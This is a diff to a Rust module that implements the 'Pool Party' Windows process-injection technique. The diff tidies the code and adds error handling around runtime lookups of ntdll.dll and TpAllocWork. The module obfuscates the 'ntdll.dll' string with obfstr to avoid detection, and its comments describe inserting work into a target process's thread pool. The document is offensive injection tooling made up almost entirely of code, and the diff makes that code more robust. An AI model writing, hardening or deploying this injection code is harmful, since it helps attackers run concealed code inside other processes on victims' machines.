@@ -1,4 +1,4 @@
-﻿#![cfg(target_os = "windows")]
+#![cfg(target_os = "windows")]
 //! Pool Party Injection Module
 //! 
 //! This module implements Pool Party injection technique - one of the
@@ -21,7 +21,8 @@
 
 #![allow(non_snake_case)]
 #![allow(non_camel_case_types)]
-#![allow(dead_code)]
+// Pool Party is Windows-only; items unused on other targets are expected.
+#![cfg_attr(not(target_os = "windows"), allow(dead_code))]
 
 use log::{info, debug, error, warn};
 
@@ -133,7 +134,10 @@ impl PoolPartyInjector {
             // 3. Insert into target's thread pool queue
 
             // For now, use simpler approach with TpSimpleTryPost
-            let ntdll = CString::new(obfstr::obfstr!("ntdll.dll").to_string()).unwrap();
+            let ntdll = match CString::new(obfstr::obfstr!("ntdll.dll").to_string()) {
+                Ok(s) => s,
+                Err(_) => return PoolPartyResult::Failed("CString alloc failed".to_string()),
+            };
             let h_ntdll = GetModuleHandleA(ntdll.as_ptr());
             
             if h_ntdll.is_null() {
@@ -141,7 +145,10 @@ impl PoolPartyInjector {
             }
 
             // Get TpAllocWork
-            let tp_alloc_work = CString::new("TpAllocWork").unwrap();
+            let tp_alloc_work = match CString::new("TpAllocWork") {
+                Ok(s) => s,
+                Err(_) => return PoolPartyResult::Failed("CString alloc failed".to_string()),
+            };
             let tp_alloc_work_fn = GetProcAddress(h_ntdll, tp_alloc_work.as_ptr());
 
             if tp_alloc_work_fn.is_null() {
